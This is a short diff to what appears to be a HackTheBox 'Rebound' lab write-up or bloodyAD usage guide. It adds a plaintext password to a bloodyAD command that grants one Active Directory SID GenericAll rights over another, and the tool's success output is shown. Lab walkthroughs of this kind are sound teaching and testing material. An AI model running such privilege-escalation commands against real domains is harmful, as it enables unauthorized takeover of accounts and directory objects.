@@ -55,7 +55,7 @@ $ bloodyAD --host dc01.rebound.htb -d rebound.htb -u oorend -p '1GR8t@$$4u' add 
 ```
 Using the SID:
 ```
-$ bloodyAD --host dc01.rebound.htb -d rebound.htb -u oorend add genericAll 'S-1-5-21-2410575906-3092493790-2123333151-1104' 'S-1-5-21-750635624-2058721901-1932338391-2617'
+$ bloodyAD --host dc01.rebound.htb -d rebound.htb -u oorend -p '1GR8t@$$4u' add genericAll 'S-1-5-21-2410575906-3092493790-2123333151-1104' 'S-1-5-21-750635624-2058721901-1932338391-2617'
 [+] S-1-5-21-750635624-2058721901-1932338391-2617 has now GenericAll on S-1-5-21-2410575906-3092493790-2123333151-1104
 ```
 
